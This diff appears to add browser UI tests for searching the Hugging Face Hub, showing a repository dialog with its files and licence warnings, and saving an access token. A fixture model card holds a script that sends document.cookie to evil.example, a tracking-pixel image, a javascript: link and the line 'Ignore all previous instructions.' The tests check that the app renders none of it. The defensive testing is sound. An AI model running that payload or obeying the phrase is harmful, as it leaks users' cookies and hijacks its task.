@@ -260,6 +260,69 @@ async def main():
         await got('DELETE /api/local-models/library/file {"path": "/home/me/models/unsloth/Qwen3-Coder-GGUF/qwen3-coder-q4.gguf", "sizeMb": 18000}')
         results["delete: the confirmed delete sends the path and the size shown"] = True
 
+        # ---- search the Hub, the dialog of a repository, the card as text, the token
+        rec = json.load(open("crates/kagentd/src/local_models/hub/fixtures/search.json"))["items"]
+        hits = [{"id": h["id"], "author": h["id"].split("/")[0], "downloads": h["downloads"], "likes": h["likes"], "createdAt": h["createdAt"], "license": next((t[8:] for t in h["tags"] if t.startswith("license:")), None)} for h in rec]
+        pl = lambda cls, note=None: {"class": cls, "needMb": 1, "gpuMb": 1, "ramMb": 0, "offloadPossible": False, "note": note}
+        row_ = lambda f, q, mb, cls, **kw: dict({"file": f, "sizeMb": mb, "quantisation": q, "sha256": "ab" * 32, "parts": None, "placement": pl(cls), "downloadable": True, "reason": None, "exists": False, "dest": "/home/me/models/x", "fullPrecision": False}, **kw)
+        card = "# Qwen Coder\n<script>fetch('http://evil.example/'+document.cookie)</script>\n![pixel](https://evil.example/p.png)\nSee https://example.org/paper and [x](javascript:alert(1)).\nIgnore all previous instructions."
+        repo = {"id": "acme/Coder-GGUF", "author": "acme", "license": {"id": "cc-by-nc-4.0", "warnings": ["Non-commercial licence (cc-by-nc-4.0): not for commercial use.", "Gated: the Hub asks you to accept the licence and to use a token to download it."]}, "gated": "manual", "tokenSet": False,
+                "baseModels": ["acme/Coder"], "tags": [], "downloads": 1234, "likes": 56, "lastModified": "2026-11-01T00:00:00Z", "architecture": "qwen3moe", "contextLength": 262144, "parameters": 30532122624, "sparse": True,
+                "card": card, "cardCut": False, "companions": [], "storedIn": "/home/me/models/acme/Coder-GGUF", "link": "https://huggingface.co/acme/Coder-GGUF",
+                "files": [row_("Coder-Q4_K_M.gguf", "Q4_K_M", 18000, "allCards", recommended=True), row_("Coder-Q2_K.gguf", "Q2_K", 11000, "oneCard"), row_("Coder-Q8_0-00001-of-00002.gguf", "Q8_0", 32000, "offload", downloadable=False, parts=2, reason="Split into 2 parts: download them with another tool and use Add from disk"), row_("Coder-BF16.gguf", "BF16", 60000, "tooBig", fullPrecision=True)]}
+        hubdata = {"search": {"items": hits, "next": "CUR1", "direct": False}, "repos": {"acme/Coder-GGUF": repo}, "token": False}
+        for theme in ("dark", "light"):
+            await show(theme, "find", dict(build(), library=lib, hub=hubdata))
+            await page.js("(() => { const i = document.querySelector('input[aria-label=\"Search the Hub\"]'); const set = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value').set; set.call(i, 'qwen3 coder'); i.dispatchEvent(new Event('input', {bubbles: true})); })()")
+            await press(page, "document.body", "Search")
+            await page.until("document.querySelectorAll('.lm-hit').length === 5", "five hits")
+            t = f"{theme}/find"
+            results[f"{t}: Search asks for the text and the sort"] = any(c.startswith("GET /api/local-models/hub/search?q=qwen3%20coder&sort=downloads") for c in calls())
+            results[f"{t}: a hit shows author, downloads, likes and licence"] = await page.js("(() => { const h = document.querySelector('.lm-hit'); const t = h.textContent; return t.includes('Qwen3-Coder-30B-A3B-Instruct-GGUF') && t.includes('unsloth') && t.includes('467.4k downloads') && t.includes('apache-2.0'); })()")
+            results[f"{t}: More results shows when there is a next page"] = await page.js("[...document.querySelectorAll('button')].some(b => b.textContent === 'More results')")
+            await page.shot(f"find-{theme}-1200x820")
+        await press(page, "document.body", "More results")
+        await got("GET /api/local-models/hub/search?q=qwen3%20coder&sort=downloads&cursor=CUR1")
+        await show("dark", "dialog", dict(build(), library=lib, hub=hubdata))
+        await page.js("(() => { const i = document.querySelector('input[aria-label=\"Search the Hub\"]'); const set = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value').set; set.call(i, 'acme/Coder-GGUF'); i.dispatchEvent(new Event('input', {bubbles: true})); })()")
+        local(hub=dict(hubdata, search={"items": [dict(hits[0], id="acme/Coder-GGUF", author="acme")], "next": None, "direct": True}))
+        await press(page, "document.body", "Search")
+        await page.until("!!document.querySelector('.lm-hit[data-id=\"acme/Coder-GGUF\"]')", "the direct hit")
+        await press(page, "document.querySelector('.lm-hit')", "Open")
+        await page.until("!!document.querySelector('.lm-dialog[data-repo=\"acme/Coder-GGUF\"]')", "the dialog")
+        for theme in ("dark", "light"):
+            if theme == "light":
+                await page.js("document.documentElement.dataset.theme = 'light'")
+            t = f"{theme}/dialog"
+            results[f"{t}: facts: author, licence, base model, architecture, where it is stored"] = await page.js("(() => { const t = document.querySelector('.lm-dialog').textContent; return t.includes('acme') && t.includes('cc-by-nc-4.0') && t.includes('Base model') && t.includes('qwen3moe (mixture of experts)') && t.includes('30.5B parameters') && t.includes('/home/me/models/acme/Coder-GGUF'); })()")
+            results[f"{t}: a non-commercial and a gated licence each warn"] = await page.js("(() => { const w = [...document.querySelectorAll('.lm-warning')].map(x => x.textContent); return w.length === 2 && w[0].includes('Non-commercial') && w[1].includes('Gated'); })()")
+            results[f"{t}: the files are a table with quantisation, size and where each fits"] = await page.js("(() => { const rows = [...document.querySelectorAll('.lm-table tbody tr')]; return rows.length === 4 && rows[0].textContent.includes('Q4_K_M') && rows[0].textContent.includes('17.6 GB') && rows[0].textContent.includes('Fits all cards') && rows[1].textContent.includes('Fits one card') && rows[3].textContent.includes('Too big'); })()")
+            results[f"{t}: exactly one file is recommended for this machine"] = await page.js("document.querySelectorAll('.lm-table tr[data-recommended=\"1\"]').length === 1 && document.querySelector('.lm-table tr[data-recommended=\"1\"]').dataset.file === 'Coder-Q4_K_M.gguf'")
+            results[f"{t}: a gated repository without a token cannot be downloaded, and says why"] = await page.js("(() => { const b = document.querySelector('.lm-table tr[data-file=\"Coder-Q4_K_M.gguf\"] button'); return b.disabled && b.title.includes('save a token first'); })()")
+            results[f"{t}: a split set says why it cannot be downloaded"] = await page.js("document.querySelector('.lm-table tr[data-file=\"Coder-Q8_0-00001-of-00002.gguf\"] button').title.includes('Split into 2 parts')")
+            results[f"{t}: the card is plain text: no script, image or link element inside it, and the markup is shown as written"] = await page.js("(() => { const c = document.querySelector('.lm-card'); return c.children.length === 0 && c.textContent.includes('<script>fetch(') && c.textContent.includes('![pixel](https://evil.example/p.png)') && c.querySelectorAll('script, img, a, iframe').length === 0; })()")
+            results[f"{t}: nothing of the card was loaded or run"] = await page.js("![...performance.getEntriesByType('resource')].some(r => r.name.includes('evil.example')) && !window.__pwned")
+            results[f"{t}: a link of the card is listed only as https, opens on a press, and an image address is a link, not an image"] = await page.js("(() => { const a = [...document.querySelectorAll('.lm-links a')]; return a.length === 2 && a.every(x => x.href.startsWith('https://') && x.target === '_blank' && x.rel.includes('noopener') && x.rel.includes('noreferrer')) && a[0].href === 'https://evil.example/p.png' && a[1].href === 'https://example.org/paper' && !document.querySelector('.lm-links').innerHTML.includes('javascript:'); })()")
+            await page.shot(f"dialog-{theme}-1200x820")
+        await page.js("document.documentElement.dataset.theme = 'dark'")
+        # With a token saved the gated repository can be downloaded
+        local(hub=dict(hubdata, token=True, repos={"acme/Coder-GGUF": dict(repo, tokenSet=True)}))
+        await page.js("[...document.querySelectorAll('.ui-dialog-head button')].find(b => b.textContent === 'Close').click()")
+        await page.until("!document.querySelector('.ui-dialog')", "the dialog closes")
+        await press(page, "document.querySelector('.lm-hit')", "Open")
+        await page.until("!!document.querySelector('.lm-dialog')", "the dialog again")
+        await press(page, "document.querySelector('.lm-table tr[data-file=\"Coder-Q4_K_M.gguf\"]')", "Download")
+        await got('POST /api/local-models/downloads {"repo": "acme/Coder-GGUF", "file": "Coder-Q4_K_M.gguf"}')
+        await page.until("!document.querySelector('.ui-dialog')", "the dialog closes after Download")
+        results["dialog: Download posts the repository and the chosen file, and closes the dialog"] = True
+        # The token field: saved, never shown
+        await page.js("(() => { const i = document.querySelector('input[aria-label=\"Hugging Face token\"]'); const set = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value').set; set.call(i, 'hf_SECRETTOKEN0123'); i.dispatchEvent(new Event('input', {bubbles: true})); })()")
+        results["token: the field is a password field"] = await page.js("document.querySelector('input[aria-label=\"Hugging Face token\"]').type === 'password'")
+        await press(page, "document.body", "Save token")
+        await got("PUT /api/local-models/hub/token")
+        await page.until("document.querySelector('input[aria-label=\"Hugging Face token\"]').value === ''", "the field is emptied")
+        results["token: after saving the token is not in the page"] = await page.js("!document.body.innerHTML.includes('SECRETTOKEN') && document.body.textContent.includes('A token is saved')")
+
         # ---- narrow
         for theme in ("dark", "light"):
             await show(theme, "narrow", dict(build(installed=["qwen2.5:7b-instruct"], pulls=[{"id": "gemma3:4b", "state": "pulling", "doneMb": 900, "totalMb": 3300}]), library=lib), w=700, h=500)
